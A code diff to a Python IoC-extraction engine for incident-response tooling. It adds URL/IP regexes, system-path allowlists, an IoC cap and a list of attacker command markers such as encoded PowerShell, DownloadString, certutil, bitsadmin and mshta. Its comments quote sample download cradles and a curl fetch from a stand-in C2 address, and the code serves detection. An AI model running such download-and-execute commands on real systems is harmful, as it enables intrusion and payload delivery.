@@ -1,6 +1,7 @@
 """Smart extraction engine for token-efficient IoC and event extraction."""
 
 import logging
+import re
 from datetime import datetime, timezone
 from typing import Any
 
@@ -16,6 +17,13 @@ from src.storage.models import (
 )
 
 logger = logging.getLogger(__name__)
+
+# Network IoCs embedded in free text (command lines, script blocks, message blobs) — e.g. a C2
+# address inside a PowerShell download cradle `IEX (...).DownloadString('http://10.50.1.99/x')`.
+# The structured ip/url fields don't carry these, so the extractor missed the actual C2.
+_URL_IN_TEXT_RE = re.compile(r"https?://[^\s'\"<>)\]}]+", re.IGNORECASE)
+# Strict dotted-quad: every octet 0-255, so PowerShell version strings (5.1.20348.4294) don't match.
+_IP_IN_TEXT_RE = re.compile(r"\b(?:(?:25[0-5]|2[0-4]\d|1?\d?\d)\.){3}(?:25[0-5]|2[0-4]\d|1?\d?\d)\b")
 
 
 # Pyramid of Pain priority mapping
@@ -77,6 +85,57 @@ _VR_TRUSTED_SUPPRESSED_TYPES = frozenset(
         IoCType.PROCESS,
     }
 )
+
+# Red #3 (shimcache/services extension) — signature-LESS bulk artifacts. shimcache rows carry no
+# Signer/Authenticode/Company field, so _vr_row_is_trusted can never suppress them and every OS
+# binary path floods the case (a live sweep captured 1000+ shimcache file_path IoCs). A row whose
+# path sits in a genuine SYSTEM-BINARY directory is benign-by-location even without a signature.
+# Deliberately NARROWER than _VR_SYSTEM_DIRS: excludes C:\ProgramData, C:\Windows\Temp, C:\Users and
+# AppData, which are common ATTACKER staging locations (so attacker binaries are still captured).
+_VR_SYSTEM_BINARY_DIRS = (
+    "c:\\windows\\system32\\",
+    "c:\\windows\\syswow64\\",
+    "c:\\windows\\winsxs\\",
+    "c:\\program files\\",
+    "c:\\program files (x86)\\",
+    "/usr/bin/",
+    "/usr/sbin/",
+    "/usr/lib/",
+    "/bin/",
+    "/sbin/",
+    "/lib/",
+    "/snap/",
+)
+# Safety backstop: never let a single VR artifact collection add more than this many IoCs, even
+# after the allowlist. IoCs are kept highest-priority-first (post dedup+prioritize); the remainder
+# are dropped with a logged count so a signature-less bulk artifact can't balloon the case.
+_VR_MAX_IOCS_PER_ARTIFACT = 300
+
+# Live-state VR enumerations (pslist / netstat) list what is ALIVE NOW: a system-path
+# process or socket is precisely what an analyst inspects (a live powershell.exe
+# -EncodedCommand under System32 is high-signal), so the benign-by-LOCATION filter —
+# built to tame signature-less BULK history like shimcache — must NOT suppress them.
+# Their own kernel-thread / core-daemon allowlist (_is_vr_noise_value) still trims noise.
+_VR_LIVE_STATE_TOOLS = ("pslist", "netstat")
+
+# Command/launch-string fields on a VR row that may carry an executed payload (scheduled
+# tasks, autoruns, services), and substrings that mark that payload as attacker-abused.
+# A row matching these must NOT be suppressed by signature/location — a signed LOLBin
+# launched with an encoded/download payload is trusted by binary but malicious by command.
+_VR_COMMAND_FIELDS = ("Command", "ExpandedCommand", "Arguments", "CommandLine", "Launch String")
+# High-confidence attacker markers only — deliberately EXCLUDES common-in-benign flags like
+# -NoProfile / -ExecutionPolicy Bypass / bare https URLs (the range's SSM/winlogbeat install
+# tasks use those), so tightening trust here doesn't re-flood the case with benign OS tasks.
+_VR_SUSPICIOUS_CMD_INDICATORS = (
+    "-encodedcommand", "-enc ", "frombase64string", "frombase64", "[convert]::from",
+    "downloadstring", "downloadfile", ".downloaddata", "webclient", "invoke-webrequest",
+    "iex(", "iex ", "invoke-expression", "certutil", "bitsadmin", "mshta ", "regsvr32 /i:http",
+)
+# User-writable staging dirs: a task/autorun command that LAUNCHES a payload from one of
+# these is attacker-backed even without an encoded/download marker (e.g.
+# `cmd.exe /c C:\Users\Public\payload.bat`). Excludes ProgramData / Windows\Temp, where the
+# range's benign SSM / installer tasks legitimately run, to avoid re-flooding the case.
+_VR_COMMAND_STAGING_DIRS = ("\\users\\public\\", "\\appdata\\", "\\downloads\\", "\\users\\default\\")
 
 # Red #3 (pslist extension) — velociraptor_pslist enumerates EVERY running process, so a
 # Linux host floods the case with kernel threads and core OS daemons (a live IR captured
@@ -420,17 +479,34 @@ class SmartExtractor:
             (["Key", "KeyPath", "MountPoint", "Entry Location"], IoCType.REGISTRY_KEY, "registry"),
         ]
 
+        # Benign de-noise (by-signature AND by-location) is for BULK enumerations
+        # (shimcache/services/autoruns), where signed OS binaries flood the case. It must
+        # NOT run on live-state enumerations (pslist/netstat): a running process/socket is
+        # inherently relevant, and most live processes are Authenticode-TRUSTED — so the
+        # signature filter alone would drop a live `powershell.exe -EncodedCommand`
+        # (verified on the range: 76 pslist rows -> 1 IoC before this). Kernel threads /
+        # core daemons on live state are still trimmed by _is_vr_noise_value + the 300 cap.
+        tool_lc = (source_tool or "").lower()
+        live_state = any(t in tool_lc for t in _VR_LIVE_STATE_TOOLS)
+
         for event in events:
             if not isinstance(event, dict):
                 continue
 
             event_code = event.get("EventID") or event.get("EventId")
-            row_trusted = self._vr_row_is_trusted(event)
+            # Live-state rows are never benign-suppressed; bulk artifacts are suppressed by
+            # signature (Signer/publisher) OR by system-binary location — UNLESS the row
+            # carries a suspicious command payload. A scheduled task / autorun that launches
+            # a SIGNED LOLBin (e.g. powershell.exe -EncodedCommand ...) is Authenticode-trusted
+            # by binary but malicious by command, so it must not be dropped on signature alone.
+            row_benign = (not live_state) and not self._vr_row_has_suspicious_command(event) and (
+                self._vr_row_is_trusted(event) or self._vr_row_is_system_binary(event)
+            )
 
             for fields, ioc_type, context_tag in vr_field_map:
-                # Red #3: signature-trusted OS rows contribute no file/hash/registry/
-                # service/command/process IoCs — that is the benign bulk-enumeration noise.
-                if row_trusted and ioc_type in _VR_TRUSTED_SUPPRESSED_TYPES:
+                # Red #3: benign OS rows contribute no file/hash/registry/service/command/
+                # process IoCs — that is the benign bulk-enumeration noise.
+                if row_benign and ioc_type in _VR_TRUSTED_SUPPRESSED_TYPES:
                     continue
                 for field in fields:
                     value = event.get(field)
@@ -466,7 +542,21 @@ class SmartExtractor:
                         )
                     )
 
-        return self._deduplicate_and_prioritize(iocs)
+        deduped = self._deduplicate_and_prioritize(iocs)
+        # Safety backstop after the allowlist: a signature-less bulk artifact can still emit a
+        # large number of distinct suspicious-path IoCs. Keep the highest-priority ones (deduped
+        # is already sorted priority-first) and drop the tail with a logged count.
+        if len(deduped) > _VR_MAX_IOCS_PER_ARTIFACT:
+            logger.warning(
+                "VR artifact %s produced %d IoCs; capping to %d (dropped %d lowest-priority) "
+                "to avoid flooding the investigation.",
+                artifact or source_tool,
+                len(deduped),
+                _VR_MAX_IOCS_PER_ARTIFACT,
+                len(deduped) - _VR_MAX_IOCS_PER_ARTIFACT,
+            )
+            deduped = deduped[:_VR_MAX_IOCS_PER_ARTIFACT]
+        return deduped
 
     @staticmethod
     def _vr_row_is_trusted(event: dict[str, Any]) -> bool:
@@ -503,6 +593,82 @@ class SmartExtractor:
         if vendor in _VR_TRUSTED_PUBLISHERS and any(path.startswith(d) for d in _VR_SYSTEM_DIRS):
             return True
         return False
+
+    # Canonical OS-shipped scheduled-task namespace — Microsoft's own tasks live under here.
+    _OS_MANAGED_TASK_DIRS = (
+        "\\system32\\tasks\\microsoft\\windows\\",
+        "\\syswow64\\tasks\\microsoft\\windows\\",
+    )
+
+    @classmethod
+    def _vr_timeline_row_is_benign(cls, event: dict[str, Any], artefact: str | None) -> bool:
+        """True for benign OS bulk-enumeration rows that must NOT become persistence timeline
+        events (Red #3 timeline parity).
+
+        Two benign signals:
+          (a) signature-trusted row (verified Microsoft/Amazon binary — see _vr_row_is_trusted);
+          (b) a scheduled task that is an OS-shipped COM-handler task: it lives under the
+              ``\\Microsoft\\Windows\\`` task namespace AND is a pure COM handler (empty
+              ``Command`` + a ``ComHandler`` GUID). Windows ships hundreds of these with no
+              signature metadata, so (a) alone missed them.
+
+        Deliberately conservative: a task with a ``Command``/``Arguments`` pointing at a
+        payload is NEVER treated as benign here — even inside the OS namespace — so a
+        payload-backed masquerade is still captured. Judged by path + content, not name.
+        """
+        # A payload-backed row (signed LOLBin launched with an abused command) is never
+        # benign — check the command BEFORE trusting the binary signature.
+        if cls._vr_row_has_suspicious_command(event):
+            return False
+        if cls._vr_row_is_trusted(event):
+            return True
+        if artefact == "Windows.System.TaskScheduler":
+            path = str(event.get("OSPath") or "").lower().replace("/", "\\")
+            in_os_namespace = any(seg in path for seg in cls._OS_MANAGED_TASK_DIRS)
+            command = str(event.get("Command") or event.get("ExpandedCommand") or "").strip()
+            com_handler = str(event.get("ComHandler") or "").strip()
+            if in_os_namespace and not command and com_handler:
+                return True
+        return False
+
+    @staticmethod
+    def _vr_row_has_suspicious_command(event: dict[str, Any]) -> bool:
+        """True when a VR row's command/launch-string carries an attacker-abuse marker
+        (encoded PowerShell, download cradle, LOLBin download). Such a row must never be
+        suppressed by signature or location — the binary may be a signed LOLBin, but the
+        command is the attack (Codex P1)."""
+        if not isinstance(event, dict):
+            return False
+        blob = " ".join(str(event.get(f) or "") for f in _VR_COMMAND_FIELDS).lower()
+        if not blob.strip():
+            return False
+        return any(ind in blob for ind in _VR_SUSPICIOUS_CMD_INDICATORS) or any(
+            d in blob for d in _VR_COMMAND_STAGING_DIRS
+        )
+
+    @staticmethod
+    def _vr_row_is_system_binary(event: dict[str, Any]) -> bool:
+        """True when the row's path is in a genuine system-BINARY directory.
+
+        Complements _vr_row_is_trusted for signature-less bulk artifacts (shimcache,
+        or services with no Signer): an unsigned binary under System32 / SysWOW64 /
+        WinSxS / Program Files (or /usr, /bin, /snap ... on Linux) is benign-by-location.
+        Deliberately excludes ProgramData / Windows\\Temp / Users / AppData so attacker
+        staging in those locations is still captured.
+        """
+        if not isinstance(event, dict):
+            return False
+        path = str(
+            event.get("EntryPath")
+            or event.get("Image Path")
+            or event.get("OSPath")
+            or event.get("Path")
+            or event.get("Exe")
+            or ""
+        ).strip().lower()
+        if not path:
+            return False
+        return any(path.startswith(d) for d in _VR_SYSTEM_BINARY_DIRS)
 
     @staticmethod
     def _is_vr_noise_value(value: str, ioc_type: IoCType) -> bool:
@@ -576,12 +742,17 @@ class SmartExtractor:
             or event.get("code")
             or self._get_nested(event, "winlog.event_id")
         )
+        # process.args (auditbeat/ECS) holds the command as an array — join it in, else a
+        # Linux `process.args=["curl","http://10.50.1.99/x"]` yields no embedded URL/IP IoC.
+        args_val = self._get_nested_list(event, "process.args")
+        args_str = " ".join(str(a) for a in args_val) if isinstance(args_val, list) else ""
         content = " ".join(
             part
             for part in (
                 event.get("message"),
                 self._get_nested(event, "process.command_line"),
                 self._get_nested(event, "winlog.event_data.CommandLine"),
+                args_str,
             )
             if part and isinstance(part, str)
         )
@@ -619,6 +790,24 @@ class SmartExtractor:
                                 str(ip), IoCType.IP, source_type, source_tool, investigation_id, _ctx(ip_field)
                             )
                         )
+
+        # Network IoCs embedded in command/message/script text — the structured ip/url fields
+        # don't carry a C2 address written inside a download cradle or an exfil POST body.
+        if content:
+            for url in _URL_IN_TEXT_RE.findall(content):
+                if self._is_valid_ioc(url, IoCType.URL):
+                    iocs.append(
+                        self._create_ioc(
+                            url, IoCType.URL, source_type, source_tool, investigation_id, _ctx("content:url")
+                        )
+                    )
+            for ip in _IP_IN_TEXT_RE.findall(content):
+                if self._is_valid_ioc(ip, IoCType.IP):
+                    iocs.append(
+                        self._create_ioc(
+                            ip, IoCType.IP, source_type, source_tool, investigation_id, _ctx("content:ip")
+                        )
+                    )
 
         # Usernames
         for user_field in [
@@ -965,6 +1154,69 @@ class SmartExtractor:
             mitre_techniques=list(mitre_techniques),
         )
 
+    # Windows event codes that warrant an elevated timeline severity.
+    _TL_HIGH_CODES = frozenset({"4625", "4672", "4697", "4698"})
+    _TL_MEDIUM_CODES = frozenset({"4624", "4688"})
+
+    def _timeline_descriptor(
+        self, event: dict[str, Any]
+    ) -> tuple[str, str, Severity, str, str | None, str | None]:
+        """Derive (event_type, summary, severity, host, user, mitre) from an ES event.
+
+        Handles both Windows (numeric event.code + winlog.* fields) and ECS/auditbeat
+        (event.action/category + process.* fields). Linux process events carry no
+        numeric event code, so without this they rendered as "Event unknown on
+        unknown"; here they get a real action/process summary instead.
+        """
+        event_code = self._get_nested(event, "event.code") or self._get_nested(event, "winlog.event_id")
+        event_action = self._get_nested(event, "event.action")
+        event_category = self._get_nested(event, "event.category")
+
+        # event_type: numeric Windows code, else the ECS action/category label.
+        event_type = str(event_code) if event_code else (event_action or event_category or "unknown")
+
+        # host/user resolve across both schemas.
+        host = self._get_nested(event, "host.name") or self._get_nested(event, "host.hostname") or "unknown"
+        user = (
+            self._get_nested(event, "user.name")
+            or self._get_nested(event, "winlog.event_data.TargetUserName")
+            or self._get_nested(event, "auditd.data.acct")
+        )
+
+        # Prefer the process/command context (ECS carries it); fall back to the
+        # Windows event id, then the bare ECS action/category label.
+        proc = self._get_nested(event, "process.name") or self._get_nested(event, "process.executable")
+        args = self._get_nested_list(event, "process.args")
+        if isinstance(args, list):
+            cmdline = " ".join(str(a) for a in args)
+        else:
+            cmdline = self._get_nested(event, "process.command_line") or ""
+        if proc:
+            summary = f"{event_action or 'process'}: {proc}"
+            if cmdline and cmdline != proc:
+                summary += f" ({cmdline[:120]})"
+        elif event_code:
+            summary = f"Event {event_code}"
+        else:
+            summary = event_action or event_category or "event"
+        if user:
+            summary += f" by {user}"
+        if host != "unknown":
+            summary += f" on {host}"
+
+        # Severity: Windows codes as before; INFO otherwise.
+        severity = Severity.INFO
+        if event_code and str(event_code) in self._TL_HIGH_CODES:
+            severity = Severity.HIGH
+        elif event_code and str(event_code) in self._TL_MEDIUM_CODES:
+            severity = Severity.MEDIUM
+
+        mitre_technique = None
+        if event_code and str(event_code) in MITRE_EVENT_MAPPING:
+            mitre_technique = MITRE_EVENT_MAPPING[str(event_code)]["technique"]
+
+        return event_type, summary, severity, host, user, mitre_technique
+
     def extract_timeline_events(
         self,
         events: list[dict[str, Any]],
@@ -988,6 +1240,12 @@ class SmartExtractor:
         timeline = []
 
         for event in events:
+            # Raw ES hits wrap the document under _source; unwrap so field lookups
+            # (host.name, event.action, process.*) resolve on both the raw-hit and
+            # the already-flattened event shape. Keep _index (lives on the hit).
+            if isinstance(event, dict) and isinstance(event.get("_source"), dict):
+                event = {**event["_source"], "_index": event.get("_index")}
+
             # Get timestamp
             timestamp_str = self._get_nested(event, "@timestamp") or self._get_nested(event, "timestamp")
             if not timestamp_str:
@@ -1002,34 +1260,13 @@ class SmartExtractor:
             except ValueError:
                 continue
 
-            # Get event details
-            event_code = (
-                self._get_nested(event, "event.code") or self._get_nested(event, "winlog.event_id") or "unknown"
-            )
-
-            # Determine severity
-            severity = Severity.INFO
-            if str(event_code) in ["4625", "4672", "4697", "4698"]:
-                severity = Severity.HIGH
-            elif str(event_code) in ["4624", "4688"]:
-                severity = Severity.MEDIUM
-
-            # Build summary
-            host = self._get_nested(event, "host.name") or "unknown"
-            user = self._get_nested(event, "user.name") or self._get_nested(event, "winlog.event_data.TargetUserName")
-            summary = f"Event {event_code}"
-            if user:
-                summary += f" by {user}"
-            summary += f" on {host}"
-
-            # Get MITRE technique
-            mitre_technique = None
-            if str(event_code) in MITRE_EVENT_MAPPING:
-                mitre_technique = MITRE_EVENT_MAPPING[str(event_code)]["technique"]
+            # Derive a schema-aware descriptor (Windows event codes OR ECS/auditbeat
+            # process events) so Linux events don't collapse to "unknown on unknown".
+            event_type, summary, severity, host, user, mitre_technique = self._timeline_descriptor(event)
 
             timeline_event = TimelineEvent(
                 timestamp=timestamp,
-                event_type=str(event_code),
+                event_type=event_type,
                 source=source_type,
                 tool=source_tool,
                 summary=summary,
@@ -1038,7 +1275,7 @@ class SmartExtractor:
                 user=user,
                 mitre_technique=mitre_technique,
                 details={
-                    "event_code": event_code,
+                    "event_code": event_type,
                     "original_index": event.get("_index"),
                 },
             )
@@ -1118,9 +1355,20 @@ class SmartExtractor:
         for event in events:
             if not isinstance(event, dict):
                 continue
+            # Red #3 (timeline parity): benign OS bulk-enumeration rows must not flood the
+            # report timeline with bogus T1053.005/persistence events (this padded reports
+            # with ~100 OS tasks and tripped the response-size hard-truncation). Rows with a
+            # real signal (unsigned payload-backed task, non-OS path) are kept — genuine
+            # persistence like the range's ...\Tasks\spawn survives.
+            if self._vr_timeline_row_is_benign(event, artefact):
+                continue
             raw = event.get(ts_field)
             ts_values = raw if isinstance(raw, list) else [raw]
             label = event.get("Name") or event.get("OSPath") or event.get("FullPath") or artefact
+            # A payload-backed row (e.g. a task launching encoded PowerShell) is real endpoint
+            # signal — mark it MEDIUM so the benign-VR timeline cap (which only trims INFO)
+            # never suppresses it, even past position 30 (Codex P2).
+            severity = Severity.MEDIUM if self._vr_row_has_suspicious_command(event) else Severity.INFO
             for ts in ts_values:
                 parsed = self._parse_timestamp(ts)
                 if not parsed:
@@ -1132,7 +1380,7 @@ class SmartExtractor:
                         source=SourceType.VELOCIRAPTOR,
                         tool=source_tool,
                         summary=f"{activity}: {label}",
-                        severity=Severity.INFO,
+                        severity=severity,
                         mitre_technique=technique,
                         details={"artefact": artefact, "activity": activity},
                     )
